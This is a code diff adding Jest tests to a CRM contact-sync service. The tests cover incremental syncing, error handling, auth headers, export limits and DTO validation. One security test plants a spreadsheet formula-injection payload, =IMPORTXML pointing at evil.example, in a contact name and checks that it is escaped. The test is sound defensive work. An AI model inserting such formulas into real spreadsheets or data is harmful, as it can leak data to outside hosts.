@@ -7,12 +7,15 @@ jest.mock('undici', () => {
   return { __esModule: true, ...actual, fetch: jest.fn() };
 });
 
+import { plainToInstance } from 'class-transformer';
+import { validate } from 'class-validator';
 import { DataSource } from 'typeorm';
 import { fetch as undiciFetch } from 'undici';
 import { Business } from '../business/entities/business.entity';
 import { Contact } from '../conversation/entities/contact.entity';
 import { Conversation } from '../conversation/entities/conversation.entity';
-import { SyncConfig } from './entities/sync-config.entity';
+import { CreateSyncConfigDto, UpdateSyncConfigDto } from './dto/sync-config.dto';
+import { SyncConfig, SyncStatus } from './entities/sync-config.entity';
 import { SyncService } from './sync.service';
 
 describe('CRM sync', () => {
@@ -118,5 +121,72 @@ describe('CRM sync', () => {
     await ds.getRepository(SyncConfig).update(saved.id, { config: { webhookUrl: 'http://127.0.0.1:2799/x' } });
     await expect(sync.triggerSync(saved.id, 'biz')).rejects.toThrow('Destination address is not allowed');
     expect(mockFetch).not.toHaveBeenCalled();
+  });
+
+  it('pushes only contacts updated after lastSyncAt on subsequent runs (FUNC-07)', async () => {
+    await addContacts(2);
+    const { id } = await sync.create('biz', { ...base, config });
+    const first = await sync.triggerSync(id, 'biz');
+    expect(first.recordsSynced).toBe(2);
+
+    const second = await sync.triggerSync(id, 'biz');
+    expect(second.recordsSynced).toBe(0);
+    expect(mockFetch).toHaveBeenCalledTimes(1);
+
+    await ds.getRepository(Contact).save({
+      businessId: 'biz',
+      waContactId: 'late@c.us',
+      name: 'Late',
+      updatedAt: new Date(Date.now() + 5000),
+    });
+    const third = await sync.triggerSync(id, 'biz');
+    expect(third.recordsSynced).toBe(1);
+    expect(sentBatches()[1].map(r => r.name)).toEqual(['Late']);
+  });
+
+  it('fails triggerSync when endpoint returns HTTP 200 with error payload and sends Bearer apiKey (FUNC-07, FUNC-08)', async () => {
+    await addContacts(1);
+    const { id } = await sync.create('biz', { ...base, config: { ...config, apiKey: 'sync-secret' } });
+    mockFetch.mockResolvedValueOnce({
+      ok: true,
+      status: 200,
+      statusText: 'OK',
+      text: () => Promise.resolve(JSON.stringify({ status: 'error', message: 'Sheet full' })),
+    });
+    await expect(sync.triggerSync(id, 'biz')).rejects.toThrow('Sheet full');
+    const firstCall = mockFetch.mock.calls[0] as [string, { headers: Record<string, string> }];
+    expect(firstCall[1].headers).toMatchObject({ Authorization: 'Bearer sync-secret' });
+    expect(await sync.findOne(id, 'biz')).toMatchObject({ syncedCount: 0, lastSyncAt: null, status: SyncStatus.ERROR });
+  });
+
+  it('neutralizes spreadsheet formula prefixes in google_sheets sync payloads (SEC-05)', async () => {
+    await ds.getRepository(Contact).save({
+      businessId: 'biz',
+      waContactId: '123@c.us',
+      name: '=IMPORTXML("https://evil.example","//a")',
+    });
+    const { id } = await sync.create('biz', { ...base, provider: 'google_sheets', config });
+    await sync.triggerSync(id, 'biz');
+    expect(sentBatches()[0][0].name).toBe(`'=IMPORTXML("https://evil.example","//a")`);
+  });
+
+  it('defaults JSON export preview to 50 rows while reporting total (PERF-01)', async () => {
+    await addContacts(65);
+    const { id } = await sync.create('biz', { ...base, config });
+    const preview = (await sync.exportData(id, 'biz', 'json')) as { total: number; data: unknown[] };
+    expect(preview.total).toBe(65);
+    expect(preview.data).toHaveLength(50);
+  });
+
+  it('returns the full entity from update and rejects unsupported DTO directions/statuses (API-01, FUNC-08)', async () => {
+    const saved = await sync.create('biz', { ...base, config });
+    const updated = await sync.update(saved.id, 'biz', { name: 'Renamed' });
+    expect(updated).toMatchObject({ id: saved.id, name: 'Renamed', provider: 'zoho_crm', dataType: 'contacts' });
+
+    const badCreate = plainToInstance(CreateSyncConfigDto, { ...base, direction: 'pull' });
+    expect((await validate(badCreate)).map(e => e.property)).toContain('direction');
+
+    const badUpdate = plainToInstance(UpdateSyncConfigDto, { status: 'banana' });
+    expect((await validate(badUpdate)).map(e => e.property)).toContain('status');
   });
 });
